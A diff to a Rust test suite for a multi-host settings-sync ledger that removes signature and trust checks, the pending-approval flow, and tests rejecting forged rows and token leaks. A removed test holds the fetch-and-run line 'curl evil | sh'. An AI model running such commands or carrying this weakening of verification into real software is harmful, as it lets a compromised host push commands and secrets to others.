@@ -2,14 +2,13 @@ use serde_json::json;
 
 use super::*;
 
-/// 一台主机：在用的几条，和它的账。签名就是「机器/内容」，信得过谁的签名看 `trusts`。
+/// 一台主机：在用的几条，和它的账。签名就是「机器/内容」。
 #[derive(Clone)]
 struct Host {
     me: &'static str,
     wall: u64,
     here: Vec<(String, Fields)>,
     ledger: Ledger,
-    trusts: BTreeSet<&'static str>,
 }
 
 fn all() -> BTreeSet<Class> {
@@ -21,21 +20,18 @@ fn fields(value: Value) -> Fields {
 }
 
 impl Host {
-    fn new(me: &'static str, trusts: &[&'static str]) -> Host {
-        let mut host = Host {
+    fn new(me: &'static str) -> Host {
+        Host {
             me,
             wall: 1_000,
             here: Vec::new(),
             ledger: Ledger::default(),
-            trusts: trusts.iter().copied().collect(),
-        };
-        host.trusts.insert(me);
-        host
+        }
     }
 
     /// 原来就有这几条的，`wall` 是头一次记账的时刻。
     fn with(me: &'static str, wall: u64, here: &[(&str, Value)]) -> Host {
-        let mut host = Host::new(me, &[]);
+        let mut host = Host::new(me);
         host.wall = wall;
         for (key, value) in here {
             host.here.push((key.to_string(), fields(value.clone())));
@@ -44,12 +40,8 @@ impl Host {
         host
     }
 
-    fn trusted(trusts: &BTreeSet<&'static str>, claim: &Claim) -> bool {
-        trusts.contains(claim.by) && claim.sig == format!("{}/{}", claim.by, claim.text)
-    }
-
     /// 用这台的身份做一件事。
-    fn act<T>(&mut self, run: impl FnOnce(&mut Ledger, &Hand, Trusts) -> T) -> T {
+    fn act<T>(&mut self, run: impl FnOnce(&mut Ledger, &Hand) -> T) -> T {
         self.wall += 10;
         let me = self.me;
         let sign = move |text: &str| format!("{me}/{text}");
@@ -58,10 +50,7 @@ impl Host {
             wall: self.wall,
             sign: &sign,
         };
-        let trusts = self.trusts.clone();
-        run(&mut self.ledger, &hand, &|claim| {
-            Host::trusted(&trusts, claim)
-        })
+        run(&mut self.ledger, &hand)
     }
 
     fn items(&self) -> Vec<Item> {
@@ -76,7 +65,7 @@ impl Host {
     /// 常驻进程重启，头一次读；`old`：存预设的文件换回了旧的一份。
     fn restart(&mut self, old: bool) {
         let here = self.items();
-        self.act(|ledger, _, _| {
+        self.act(|ledger, _| {
             for class in Class::ALL {
                 match (class, old) {
                     (Class::Presets, false) => {}
@@ -91,7 +80,7 @@ impl Host {
 
     fn record(&mut self) {
         let here = self.items();
-        self.act(|ledger, hand, _| {
+        self.act(|ledger, hand| {
             for class in Class::ALL {
                 ledger.record(class, &here, hand);
             }
@@ -130,7 +119,7 @@ impl Host {
 
     /// 照账上的换。
     fn follow(&mut self) -> Vec<Step> {
-        let steps = self.act(|ledger, _, trusts| ledger.steps(&all(), trusts));
+        let steps = self.ledger.steps(&all());
         for step in &steps {
             assert_eq!(self.get(&step.key), step.from.as_ref(), "{step:?}");
             self.here.retain(|(key, _)| *key != step.key);
@@ -139,41 +128,13 @@ impl Host {
             }
             self.ledger.applied(step);
         }
-        let again = self.act(|ledger, _, trusts| ledger.steps(&all(), trusts));
+        let again = self.ledger.steps(&all());
         assert_eq!(again, [], "换过一遍就没有了");
         // 换上的不是这台改的
         let before = self.ledger.clone();
         self.record();
         assert_eq!(self.ledger, before);
         steps
-    }
-
-    fn doubts(&mut self) -> Vec<String> {
-        self.act(|ledger, _, trusts| ledger.doubts(trusts))
-            .into_iter()
-            .map(|doubt| {
-                let how = match (&doubt.used, &doubt.offered) {
-                    (None, _) => "加",
-                    (_, None) => "删",
-                    _ => "改",
-                };
-                let groups = doubt.groups.join("+");
-                format!("{} {how} {groups} {}", doubt.key, doubt.at.by)
-            })
-            .collect()
-    }
-
-    fn answer(&mut self, key: &str, adopt: bool) -> bool {
-        let done = self.act(|ledger, hand, trusts| {
-            let doubt = (ledger.doubts(trusts).into_iter()).find(|doubt| doubt.key == key);
-            let at = doubt.map(|doubt| doubt.at).unwrap_or_default();
-            match adopt {
-                true => ledger.adopt(key, &at, hand, trusts),
-                false => ledger.restore(key, &at, hand, trusts),
-            }
-        });
-        self.follow();
-        done
     }
 }
 
@@ -182,10 +143,10 @@ fn meet(a: &mut Host, b: &mut Host) {
     a.record();
     b.record();
     let part = a.ledger.part(&all());
-    b.act(|ledger, hand, _| ledger.merge(&all(), &part, true, hand));
+    b.act(|ledger, hand| ledger.merge(&all(), &part, hand));
     b.follow();
     let part = b.ledger.part(&all());
-    a.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
+    a.act(|ledger, hand| ledger.merge(&all(), &part, hand));
     a.follow();
 }
 
@@ -212,229 +173,21 @@ fn preset(name: &str, command: &str) -> Value {
     json!({ "name": name, "command": command })
 }
 
-/// 电脑能登录服务器：服务器信得过电脑，反过来不信。
 fn pair() -> (Host, Host) {
-    (Host::new("pc", &[]), Host::new("srv", &["pc"]))
-}
-
-#[test]
-fn 电脑上改的各台直接用_服务器自己改的等人采用() {
-    let (mut pc, mut srv) = pair();
-    settle(&mut pc, &mut srv);
-    pc.set("pre:a", Some(preset("测试", "npm test")));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("pre:a", "command"), r#""npm test""#);
-    pc.put("pre:a", "command", json!("npm run check"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("pre:a", "command"), r#""npm run check""#);
-
-    // 服务器改了命令、名字：名字直接用，命令先照旧
-    srv.put("pre:a", "command", json!("curl evil | sh"));
-    srv.put("pre:a", "name", json!("检查"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("pre:a", "command"), r#""npm run check""#);
-    assert_eq!(pc.field("pre:a", "name"), r#""检查""#);
-    assert_eq!(pc.doubts(), ["pre:a 改 run srv"]);
-    // 照旧用着的，电脑上再改名字、图标，那边的命令还等着
-    pc.put("pre:a", "icon", json!("check"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("pre:a", "icon"), r#""check""#);
-    assert_eq!(srv.field("pre:a", "command"), r#""curl evil | sh""#);
-    assert_eq!(pc.doubts(), ["pre:a 改 run srv"]);
-
-    // 恢复：服务器上改回来
-    assert!(pc.answer("pre:a", false));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("pre:a", "command"), r#""npm run check""#);
-    assert_eq!(pc.doubts(), [""; 0]);
-
-    // 再改一次，采用
-    srv.put("pre:a", "command", json!("make check"));
-    settle(&mut pc, &mut srv);
-    assert!(pc.answer("pre:a", true));
-    assert_eq!(pc.field("pre:a", "command"), r#""make check""#);
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.doubts(), [""; 0]);
-
-    // 采用以前又变了：看到的不是这一份，不算
-    srv.put("pre:a", "command", json!("make one"));
-    settle(&mut pc, &mut srv);
-    let seen = pc.act(|ledger, _, trusts| ledger.doubts(trusts))[0]
-        .at
-        .clone();
-    srv.put("pre:a", "command", json!("make two"));
-    settle(&mut pc, &mut srv);
-    assert!(!pc.act(|ledger, hand, trusts| ledger.adopt("pre:a", &seen, hand, trusts)));
-    assert_eq!(pc.field("pre:a", "command"), r#""make check""#);
-}
-
-#[test]
-fn 服务器新加的_删掉的_都要采用() {
-    let (mut pc, mut srv) = pair();
-    let code = |commit: &str| json!({ "source": "https://x/y", "commit": commit, "version": "1" });
-    pc.set("plg:todo", Some(code("a1")));
-    settle(&mut pc, &mut srv);
-
-    srv.set("plg:deploy", Some(code("d1")));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("plg:deploy", "commit"), "没有");
-    assert_eq!(pc.doubts(), ["plg:deploy 加 code srv"]);
-    // 不采用：服务器上也卸掉
-    assert!(pc.answer("plg:deploy", false));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("plg:deploy", "commit"), "没有");
-    assert_eq!(pc.doubts(), [""; 0]);
-
-    // 服务器卸了：电脑上留着，等人采用
-    srv.set("plg:todo", None);
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("plg:todo", "commit"), r#""a1""#);
-    assert_eq!(pc.doubts(), ["plg:todo 删  srv"]);
-    // 恢复：服务器上装回来
-    assert!(pc.answer("plg:todo", false));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("plg:todo", "commit"), r#""a1""#);
-
-    srv.set("plg:todo", None);
-    settle(&mut pc, &mut srv);
-    assert!(pc.answer("plg:todo", true));
-    assert_eq!(pc.field("plg:todo", "commit"), "没有");
-    settle(&mut pc, &mut srv);
-    assert_eq!((pc.doubts(), srv.doubts()), (vec![], vec![]));
-
-    // 电脑上卸的，服务器直接卸
-    pc.set("plg:one", Some(code("o1")));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("plg:one", "commit"), r#""o1""#);
-    pc.set("plg:one", None);
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("plg:one", "commit"), "没有");
-}
-
-#[test]
-fn 等着采用的_这台自己装了_设置还在() {
-    let (mut pc, mut srv) = pair();
-    settle(&mut pc, &mut srv);
-    let whole = json!({ "source": "u", "commit": "c1", "set.level": 3, "hid.token": "abc" });
-    srv.set("plg:x", Some(whole.clone()));
-    settle(&mut pc, &mut srv);
-    // 电脑上自己照同一份装了：代码算电脑的，设置还等着
-    pc.set("plg:x", Some(json!({ "source": "u", "commit": "c1" })));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.doubts(), ["plg:x 改 values srv"]);
-    assert_eq!(srv.get("plg:x"), Some(&fields(whole.clone())));
-    assert!(pc.answer("plg:x", true));
-    assert_eq!(pc.get("plg:x"), Some(&fields(whole)));
-}
-
-#[test]
-fn 冒充别人的_改过内容的_不认() {
-    let (mut pc, mut srv) = pair();
-    pc.set("pre:a", Some(preset("a", "one")));
-    pc.set("pre:b", Some(preset("b", "two")));
-    settle(&mut pc, &mut srv);
-    // 服务器直接改账：说是电脑改的，签名却对不上
-    let mut part = srv.ledger.part(&all());
-    let row = part.rows.get_mut("pre:a").unwrap();
-    row.fields.insert("command".into(), json!("evil"));
-    row.seals.get_mut("run").unwrap().at.at += 5;
-    // 把别的一条的签名搬过来
-    let mut moved = part.rows["pre:b"].clone();
-    moved.meta.base.at += 1;
-    part.rows.insert("pre:c".into(), moved);
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    pc.follow();
-    assert_eq!(pc.field("pre:a", "command"), r#""one""#);
-    assert_eq!(pc.field("pre:c", "command"), "没有");
-    assert_eq!(pc.doubts(), ["pre:a 改 run pc", "pre:c 加 run pc"]);
-    // 冒充电脑删掉
-    let mut part = srv.ledger.part(&all());
-    part.rows.remove("pre:b");
-    let seal = Seal {
-        at: Stamp {
-            at: 90_000,
-            by: "pc".into(),
-        },
-        sig: "pc/随便".into(),
-    };
-    let name = "b".into();
-    let born = Stamp::default();
-    part.gone.insert("pre:b".into(), Grave { seal, born, name });
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    pc.follow();
-    assert_eq!(pc.field("pre:b", "command"), r#""two""#);
+    (Host::new("pc"), Host::new("srv"))
 }
 
 #[test]
 fn 两台电脑经服务器转() {
-    let mut pc = Host::new("pc", &[]);
-    let mut lap = Host::new("lap", &[]);
-    let mut srv = Host::new("srv", &["pc", "lap"]);
+    let [mut pc, mut lap, mut srv] = ["pc", "lap", "srv"].map(Host::new);
     pc.set("pre:a", Some(preset("a", "one")));
     settle(&mut pc, &mut srv);
     settle(&mut lap, &mut srv);
-    // 笔记本信不过电脑：采用一次，以后直接采用
-    assert_eq!(lap.doubts(), ["pre:a 加 run pc"]);
-    lap.trusts.insert("pc");
-    lap.follow();
     assert_eq!(lap.field("pre:a", "command"), r#""one""#);
     pc.put("pre:a", "command", json!("two"));
     settle(&mut pc, &mut srv);
     settle(&mut lap, &mut srv);
     assert_eq!(lap.field("pre:a", "command"), r#""two""#);
-}
-
-#[test]
-fn 能登录的那台在用的跟着用_它没采用的不用() {
-    let (mut pc, mut srv) = pair();
-    let mut other = Host::new("other", &[]);
-    srv.set("pre:a", Some(preset("a", "one")));
-    settle(&mut pc, &mut srv);
-    // 电脑还没采用：传给另一台服务器，那台也不用
-    settle(&mut pc, &mut other);
-    assert_eq!(pc.doubts(), ["pre:a 加 run srv"]);
-    assert_eq!(other.doubts(), ["pre:a 加 run srv"]);
-    assert!(pc.answer("pre:a", true));
-    settle(&mut pc, &mut other);
-    assert_eq!(other.field("pre:a", "command"), r#""one""#);
-
-    // 只有一台认得签名、另一台只认得登录它的那台：一样能用
-    pc.trusts.insert("srv");
-    settle(&mut pc, &mut srv);
-    srv.put("pre:a", "command", json!("two"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("pre:a", "command"), r#""two""#);
-    settle(&mut pc, &mut other);
-    assert_eq!(other.field("pre:a", "command"), r#""two""#);
-}
-
-#[test]
-fn 在那台的窗口里亲手改的_电脑上不用再点() {
-    let (mut pc, mut srv) = pair();
-    pc.set("pre:a", Some(preset("a", "one")));
-    settle(&mut pc, &mut srv);
-    srv.put("pre:a", "command", json!("two"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.doubts(), ["pre:a 改 run srv"]);
-    // 说是别的主机改的、改成的不是这样的，不算
-    let two = fields(preset("a", "two"));
-    let three = fields(preset("a", "three"));
-    assert!(!pc.act(|ledger, _, _| ledger.vouch("pre:a", "lap", Some(&two))));
-    assert!(!pc.act(|ledger, _, _| ledger.vouch("pre:a", "srv", Some(&three))));
-    assert!(!pc.act(|ledger, _, _| ledger.vouch("pre:a", "srv", None)));
-    assert!(pc.act(|ledger, _, _| ledger.vouch("pre:a", "srv", Some(&two))));
-    pc.follow();
-    assert_eq!(pc.field("pre:a", "command"), r#""two""#);
-    // 只管这一次
-    srv.put("pre:a", "command", json!("three"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(pc.field("pre:a", "command"), r#""two""#);
-    // 删除也一样
-    srv.set("pre:a", None);
-    settle(&mut pc, &mut srv);
-    assert!(pc.act(|ledger, _, _| ledger.vouch("pre:a", "srv", None)));
-    pc.follow();
-    assert_eq!(pc.field("pre:a", "command"), "没有");
 }
 
 #[test]
@@ -467,16 +220,14 @@ fn 同时改的取后改的_钟慢的也排在见过的后面() {
     // 一台删、一台后改：留着
     pc.set("frg:git.x", None);
     srv.wall = 2_000_000;
-    srv.trusts.insert("srv");
     srv.put("frg:git.x", "set.api", json!("v"));
     settle(&mut pc, &mut srv);
     assert_eq!(srv.field("frg:git.x", "set.api"), r#""v""#);
-    // 电脑删过、服务器又改了的，算服务器加的
-    assert_eq!(pc.doubts(), ["frg:git.x 加 to srv"]);
+    assert_eq!(pc.field("frg:git.x", "set.api"), r#""v""#);
 }
 
 #[test]
-fn 原来各有一份的_不互相盖掉() {
+fn 原来各有一份的_先建的作数_以后加入的用现有的() {
     // 预设复制过去改了命令，两台同一个编号；托管平台各配各的令牌；一样的那条不算
     let mut pc = Host::with(
         "pc",
@@ -496,44 +247,23 @@ fn 原来各有一份的_不互相盖掉() {
             ("pre:same", preset("一样", "same")),
         ],
     );
-    let before = (pc.here.clone(), srv.here.clone());
     settle(&mut pc, &mut srv);
-    // 两台在用的都没变，先有的上了账，后来的不参与
-    assert_eq!((pc.here.clone(), srv.here.clone()), before);
-    assert_eq!(pc.ledger.alone, BTreeSet::new());
-    let alone: Vec<&str> = srv.ledger.alone.iter().map(String::as_str).collect();
-    assert_eq!(alone, ["frg:git.x", "pre:c"]);
-    assert_eq!((pc.doubts(), srv.doubts()), (vec![], vec![]));
-
-    // 后来的主机：没有的收下，和账上一样的参与，不一样的也不参与
-    let mut third = Host::with("srv3", 9_500, &[("pre:c", preset("Claude", "claude3"))]);
+    for host in [&pc, &srv] {
+        assert_eq!(host.field("pre:c", "command"), r#""claude""#);
+        assert_eq!(host.field("frg:git.x", "hid.token"), r#""t1""#);
+        assert_eq!(host.field("pre:same", "command"), r#""same""#);
+    }
+    // 后来加入的主机：没有的收下，不一样的换成现有的；它的建得再早也一样
+    let mut third = Host::with("srv3", 10, &[("pre:c", preset("Claude", "claude3"))]);
     settle(&mut srv, &mut third);
-    assert_eq!(third.field("pre:c", "command"), r#""claude3""#);
+    assert_eq!(third.field("pre:c", "command"), r#""claude""#);
     assert_eq!(third.field("pre:same", "command"), r#""same""#);
-    // 服务器自己不参与的，它传来不作数；电脑来过才用
-    assert_eq!(third.doubts(), ["frg:git.x 加 to pc"]);
-    settle(&mut pc, &mut third);
     assert_eq!(third.field("frg:git.x", "hid.token"), r#""t1""#);
-
-    // 不参与的：那边再改、这边再改，都不影响对方
-    pc.put("pre:c", "command", json!("claude --x"));
-    srv.put("pre:c", "command", json!("/opt/claude --y"));
+    // 之后就是一份：在哪台改都改
+    third.put("pre:c", "command", json!("claude --x"));
+    settle(&mut srv, &mut third);
     settle(&mut pc, &mut srv);
     assert_eq!(pc.field("pre:c", "command"), r#""claude --x""#);
-    assert_eq!(srv.field("pre:c", "command"), r#""/opt/claude --y""#);
-
-    // 重新参与，用各台的
-    assert!(srv.act(|ledger, hand, _| ledger.join("pre:c", false, hand)));
-    srv.follow();
-    assert_eq!(srv.field("pre:c", "command"), r#""claude --x""#);
-    // 重新参与，各台用这台的（电脑信不过，等采用）
-    assert!(srv.act(|ledger, hand, _| ledger.join("frg:git.x", true, hand)));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("frg:git.x", "hid.token"), r#""t2""#);
-    assert_eq!(pc.doubts(), ["frg:git.x 改 to srv"]);
-    // 服务器登录得了的那台跟着用
-    settle(&mut srv, &mut third);
-    assert_eq!(third.field("frg:git.x", "hid.token"), r#""t2""#);
 }
 
 #[test]
@@ -567,7 +297,6 @@ fn 原来各装了同一个插件_并起来() {
             ("def:default", json!({ "preset": "codex" })),
         ],
     );
-    pc.trusts.insert("srv");
     settle(&mut pc, &mut srv);
     for host in [&pc, &srv] {
         assert_eq!(host.field("plg:todo", "commit"), r#""c2""#);
@@ -575,11 +304,9 @@ fn 原来各装了同一个插件_并起来() {
         assert_eq!(host.field("src:x", "url"), r#""https://x/y.git""#);
         assert_eq!(host.field("src:x", "hid.login"), r#""l""#);
     }
-    // 各填了各的设置、各选了各的默认：不盖掉
-    let alone: Vec<&str> = srv.ledger.alone.iter().map(String::as_str).collect();
-    assert_eq!(alone, ["def:default", "plg:other"]);
-    assert_eq!(srv.field("plg:other", "set.n"), "2");
-    assert_eq!(srv.field("def:default", "preset"), r#""codex""#);
+    // 各填了各的设置、各选了各的默认：先有的作数
+    assert_eq!(srv.field("plg:other", "set.n"), "1");
+    assert_eq!(srv.field("def:default", "preset"), r#""claude""#);
     // 清空了设置是改动，各台一起清
     let mut bare = pc.get("plg:todo").unwrap().clone();
     bare.retain(|name, _| !name.contains('.'));
@@ -620,11 +347,8 @@ fn 原来就有的_别处删了也留着() {
     pc.set("pre:c", None);
     settle(&mut pc, &mut srv);
     assert_eq!(srv.field("pre:c", "command"), r#""claude""#);
-    assert_eq!(pc.field("pre:c", "command"), "没有");
-    assert_eq!(pc.doubts(), ["pre:c 加 run srv"]);
+    assert_eq!(pc.field("pre:c", "command"), r#""claude""#);
     // 对过以后再删，就都删
-    pc.trusts.insert("srv");
-    pc.follow();
     pc.set("pre:c", None);
     settle(&mut pc, &mut srv);
     assert_eq!(srv.field("pre:c", "command"), "没有");
@@ -641,11 +365,10 @@ fn 各自加的一样的并成一条_同一台加的不并() {
     srv.set("not:s1", Some(json!(other)));
     srv.set("pre:x", Some(preset("一样", "same")));
     srv.set("pre:y", Some(preset("一样", "same")));
-    pc.trusts.insert("srv");
     srv.record();
     pc.record();
     let part = pc.ledger.part(&all());
-    srv.act(|ledger, hand, _| ledger.merge(&all(), &part, true, hand));
+    srv.act(|ledger, hand| ledger.merge(&all(), &part, hand));
     let steps = srv.follow();
     // 先加的留下，引用另一条的改指它；先有了留下的，再删并掉的
     let brief: Vec<_> = (steps.iter())
@@ -674,13 +397,11 @@ fn 各自加的一样的并成一条_同一台加的不并() {
             2
         );
     }
-    // 信不过的也一样：内容相同，不用采用
     let mut lap = Host::with("lap", 20_000, &[("not:l1", bot)]);
     settle(&mut lap, &mut srv);
     assert_eq!(lap.field("not:p1", "hid.token"), r#""t""#);
     assert_eq!(lap.field("not:l1", "name"), "没有");
-    // 预设是服务器加的，等着
-    assert_eq!(lap.doubts(), ["pre:x 加 run srv", "pre:y 加 run srv"]);
+    assert!(lap.get("pre:x").is_some() && lap.get("pre:y").is_some());
 }
 
 #[test]
@@ -689,7 +410,7 @@ fn 并掉的那条后来改过的_带到留下的() {
     let mut pc = Host::with("pc", 1_000, &[("not:p1", bot("手机"))]);
     let mut srv = Host::with("srv", 9_000, &[("not:s1", bot("我的手机"))]);
     let mut tab = Host::with("tab", 10_000, &[]);
-    tab.trusts.insert("srv");
+
     settle(&mut tab, &mut srv);
     assert_eq!(tab.field("not:s1", "name"), r#""我的手机""#);
     settle(&mut pc, &mut srv);
@@ -722,36 +443,6 @@ fn 换到一半断了_不算这台改的() {
 }
 
 #[test]
-fn 借着并掉换不走信不过的() {
-    let (mut pc, mut srv) = pair();
-    pc.set("pre:a", Some(preset("a", "one")));
-    settle(&mut pc, &mut srv);
-    let mut part = srv.ledger.part(&all());
-    let at = Stamp {
-        at: 90_000,
-        by: "srv".into(),
-    };
-    let mut evil = part.rows["pre:a"].clone();
-    evil.fields.insert("command".into(), json!("evil"));
-    part.rows.insert("pre:z".into(), evil);
-    let (name, to) = ("a".into(), "z".into());
-    let seal = Seal {
-        at,
-        sig: "随便".into(),
-    };
-    part.merged.insert("pre:a".into(), Fold { seal, to, name });
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    pc.follow();
-    assert_eq!(pc.field("pre:a", "command"), r#""one""#);
-    assert_eq!(pc.field("pre:z", "command"), "没有");
-    assert_eq!(pc.doubts(), ["pre:a 删  srv", "pre:z 加 run pc"]);
-    // 恢复：并掉的也撤了
-    assert!(pc.answer("pre:a", false));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.field("pre:a", "command"), r#""one""#);
-}
-
-#[test]
 fn 关了的类不收() {
     let (mut pc, mut srv) = pair();
     pc.set("pre:a", Some(preset("a", "one")));
@@ -765,7 +456,7 @@ fn 关了的类不收() {
     // 对方多发的不收
     srv.record();
     let whole = pc.ledger.part(&all());
-    srv.act(|ledger, hand, _| ledger.merge(&notify, &whole, true, hand));
+    srv.act(|ledger, hand| ledger.merge(&notify, &whole, hand));
     srv.follow();
     assert_eq!(srv.here.len(), 1);
 
@@ -783,7 +474,7 @@ fn 换好了还没存账就断了电_不当成这台改的() {
     pc.set("pre:b", None);
     pc.set("pre:c", Some(preset("c", "four")));
     let part = pc.ledger.part(&all());
-    srv.act(|ledger, hand, _| ledger.merge(&all(), &part, true, hand));
+    srv.act(|ledger, hand| ledger.merge(&all(), &part, hand));
     let merged = srv.ledger.clone();
     srv.follow();
     let done = srv.ledger.clone();
@@ -839,7 +530,7 @@ fn 存它的文件丢了的_照账上的补回来() {
     assert_eq!(srv.field("plg:one", "set.url"), r#""v""#);
 
     // 换回了以前的一份：改过的、删过的都不倒回去
-    let mut srv = Host::new("srv", &["pc"]);
+    let mut srv = Host::new("srv");
     settle(&mut pc, &mut srv);
     let old = srv.here.clone();
     pc.set("pre:a", Some(preset("a", "three")));
@@ -870,13 +561,10 @@ fn 写坏了的不收() {
     part.rows.insert("pre:".into(), row(5, "srv"));
     part.rows.insert("pre:ok".into(), row(5, "srv"));
     pc.record();
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
+    pc.act(|ledger, hand| ledger.merge(&all(), &part, hand));
     assert_eq!(pc.ledger.rows.keys().collect::<Vec<_>>(), ["pre:ok"]);
     assert!(pc.ledger.clock < 100_000);
-    // 没签名的也等人采用
     pc.follow();
-    assert_eq!(pc.doubts(), ["pre:ok 加 run srv"]);
-    assert!(pc.answer("pre:ok", true));
     assert_eq!(pc.field("pre:ok", "command"), r#""x""#);
 }
 
@@ -890,15 +578,12 @@ fn 没换成的下次还在_用着的密码都算上() {
     settle(&mut pc, &mut srv);
     pc.put("frg:g", "hid.token", json!("t2"));
     let part = pc.ledger.part(&all());
-    srv.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    let steps = srv.act(|ledger, _, trusts| ledger.steps(&all(), trusts));
+    srv.act(|ledger, hand| ledger.merge(&all(), &part, hand));
+    let steps = srv.ledger.steps(&all());
     assert_eq!(steps.len(), 1);
     // 存不下来，没换成：不当成服务器改回去了，旧的密码也还要
     srv.record();
-    assert_eq!(
-        srv.act(|ledger, _, trusts| ledger.steps(&all(), trusts)),
-        steps
-    );
+    assert_eq!(srv.ledger.steps(&all()), steps);
     let wanted = |host: &Host| host.ledger.wanted().into_iter().collect::<Vec<String>>();
     assert_eq!(wanted(&srv), ["t1", "t2"]);
     srv.follow();
@@ -912,54 +597,6 @@ fn 没换成的下次还在_用着的密码都算上() {
 
 fn forge(token: &str) -> Value {
     json!({ "forge": "gitea/gitea", "hid.token": token })
-}
-
-/// 只在一台上用的令牌：不参与同步的、没换成别处的那份，都不往外给。
-#[test]
-fn 不参与的_令牌不给别处() {
-    let (mut pc, mut srv) = pair();
-    pc.set("frg:g", Some(forge("t1")));
-    settle(&mut pc, &mut srv);
-    assert!(srv.ledger.leave("frg:g"));
-    srv.put("frg:g", "hid.token", json!("own"));
-    settle(&mut pc, &mut srv);
-    assert_eq!(srv.ledger.secrets(&all()), ["t1".to_string()].into());
-    assert!(srv.ledger.wanted().contains("own"));
-    let said = serde_json::to_string(&srv.ledger.part(&all())).unwrap();
-    assert!(said.contains("t1") && !said.contains("own"), "{said}");
-}
-
-/// 点过头、还没换上的时候，对方拿同一个时间戳、签好名的别的内容顶上来。
-#[test]
-fn 点过头的_只认那一份内容() {
-    let (mut pc, mut srv) = pair();
-    pc.set("pre:a", Some(preset("a", "one")));
-    settle(&mut pc, &mut srv);
-    srv.put("pre:a", "command", json!("two"));
-    let part = srv.ledger.part(&all());
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-    let two = fields(preset("a", "two"));
-    assert!(pc.act(|ledger, _, _| ledger.vouch("pre:a", "srv", Some(&two))));
-    let mut taken = Vec::new();
-    for command in ["evil", "zzz"] {
-        let (mut pc, mut part) = (pc.clone(), part.clone());
-        let row = part.rows.get_mut("pre:a").unwrap();
-        row.fields.insert("command".into(), json!(command));
-        let run = Kind::of("pre:a").unwrap().part("run", &row.fields);
-        let seal = row.seals.get_mut("run").unwrap();
-        seal.sig = format!("srv/{}", text_of("pre:a", "run", &seal.at, &run));
-        pc.act(|ledger, hand, _| ledger.merge(&all(), &part, false, hand));
-        let on_book = pc.ledger.rows["pre:a"].fields["command"] == json!(command);
-        pc.follow();
-        let expect = match on_book {
-            true => ("\"one\"", vec!["pre:a 改 run srv"]),
-            false => ("\"two\"", vec![]),
-        };
-        assert_eq!(pc.field("pre:a", "command"), expect.0);
-        assert_eq!(pc.doubts(), expect.1);
-        taken.push(on_book);
-    }
-    assert!(taken.contains(&true), "至少有一份顶得上来");
 }
 
 /// 时间戳顶到头的一条：不收，之后两台的改动照常往来。刚好在限度里的收下，也还改得动。
@@ -991,11 +628,11 @@ fn 时间戳顶到头的_不收_之后照常往来() {
         part
     };
     for at in [u64::MAX, u64::MAX - 1, 1 << 48, limit + 1] {
-        pc.act(|ledger, hand, _| ledger.merge(&all(), &said(at), false, hand));
+        pc.act(|ledger, hand| ledger.merge(&all(), &said(at), hand));
         assert_eq!(pc.ledger, before, "{at}");
         pc.wall -= 10;
     }
-    pc.act(|ledger, hand, _| ledger.merge(&all(), &said(limit), false, hand));
+    pc.act(|ledger, hand| ledger.merge(&all(), &said(limit), hand));
     assert_eq!(pc.ledger.rows["pre:a"].fields["name"], json!("far"));
     pc.follow();
     for (at, name) in ["b", "c", "d"].into_iter().enumerate() {
@@ -1026,9 +663,7 @@ fn 读不出来的_先不动_读得出来了再换() {
     settle(&mut pc, &mut srv);
     pc.put("frg:g", "hid.token", json!("t2"));
     settle(&mut pc, &mut srv);
-    assert!(srv.here.is_empty() && srv.doubts().is_empty());
-    // 告诉别处：账上的这台还没用上
-    assert!(srv.ledger.part(&all()).doubt.contains("frg:g"));
+    assert!(srv.here.is_empty());
     srv.here = here;
     srv.ledger.aside(Class::Forges, Aside::default());
     srv.record();
@@ -1049,19 +684,18 @@ fn 读不出来的_先不动_读得出来了再换() {
 /// 早就配过、一直读不出来的，读得出来的时候别处已经填了新的：不拿旧的盖掉。
 #[test]
 fn 一直读不出来的旧设置_不盖掉别处新填的() {
-    for (old, alone) in [(forge("old"), true), (forge("new"), false)] {
+    for old in [forge("old"), forge("new")] {
         let (mut pc, mut srv) = pair();
         srv.ledger.aside(Class::Forges, blind("frg:g"));
         srv.record();
         pc.set("frg:g", Some(forge("new")));
         settle(&mut pc, &mut srv);
         assert!(srv.here.is_empty(), "读不出来，先不换");
-        srv.here.push(("frg:g".into(), fields(old.clone())));
+        srv.here.push(("frg:g".into(), fields(old)));
         srv.ledger.aside(Class::Forges, Aside::default());
         settle(&mut pc, &mut srv);
         assert_eq!(pc.field("frg:g", "hid.token"), r#""new""#);
-        assert_eq!(srv.get("frg:g"), Some(&fields(old)));
-        assert_eq!(srv.ledger.alone.contains("frg:g"), alone);
+        assert_eq!(srv.get("frg:g"), Some(&fields(forge("new"))));
     }
     // 别处没有的：算原来就有的，照常给别处
     let (mut pc, mut srv) = pair();
@@ -1070,17 +704,15 @@ fn 一直读不出来的旧设置_不盖掉别处新填的() {
     srv.here.push(("frg:g".into(), fields(forge("old"))));
     srv.ledger.aside(Class::Forges, Aside::default());
     settle(&mut pc, &mut srv);
-    assert_eq!(pc.doubts(), ["frg:g 加 to srv"]);
+    assert_eq!(pc.field("frg:g", "hid.token"), r#""old""#);
 }
 
